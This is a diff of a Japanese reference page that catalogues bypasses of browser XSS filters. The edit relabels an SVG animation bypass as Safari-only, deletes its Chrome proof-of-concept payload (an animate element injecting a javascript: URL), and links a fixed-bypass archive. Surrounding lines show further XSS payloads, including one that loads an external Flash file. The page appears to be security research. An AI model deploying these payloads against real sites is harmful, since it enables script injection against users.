@@ -18,7 +18,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [任意のCSSの記述](#任意のcssの記述)
   - [バイパス](#バイパス)
     - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
-    - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
+    - [SVGアニメーションのvalues属性の利用(Safariのみ)](#svgアニメーションのvalues属性の利用safariのみ)
     - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
       - [Flashの利用](#flashの利用)
       - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
@@ -182,19 +182,12 @@ https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%
 <object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
 ```
 
-### SVGアニメーションのvalues属性の利用
+### SVGアニメーションのvalues属性の利用(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 
 参考URL:
 * https://bugs.chromium.org/p/chromium/issues/detail?id=709365
-
-PoC(Chrome):
-
-https://vulnerabledoma.in/bypass/text?q=%3Csvg%3E%3Canimate%20href=%23x%20attributeName=href%20values=%26%23x3000%3Bjavascript:alert(1)%20/%3E%3Ca%20id=x%3E%3Crect%20width=100%20height=100%20/%3E%3C/a%3E
-```html
-<svg><animate href=#x attributeName=href values=&#x3000;javascript:alert(1) /><a id=x><rect width=100 height=100 /></a>
-```
 
 PoC(Safari):
 
@@ -484,7 +477,7 @@ PoC:
 </form>
 ```
 ## 過去のバイパス
-WIP
+[Fixed Bypass Archive](https://github.com/masatokinugawa/filterbypass/wiki/Fixed-Bypass-Archive#xss-auditor) にて掲載。
 
 # IE/EdgeのXSSフィルター
 
@@ -972,4 +965,4 @@ https://vulnerabledoma.in/bypass/text?q=%3Csvg%3E%3Cstyle%3E@%26bsol%3B0069mport
 ```
 
 ## 過去のバイパス
-WIP
+[Fixed Bypass Archive](https://github.com/masatokinugawa/filterbypass/wiki/Fixed-Bypass-Archive#ieedge%E3%81%AExss%E3%83%95%E3%82%A3%E3%83%AB%E3%82%BF%E3%83%BC) にて掲載。
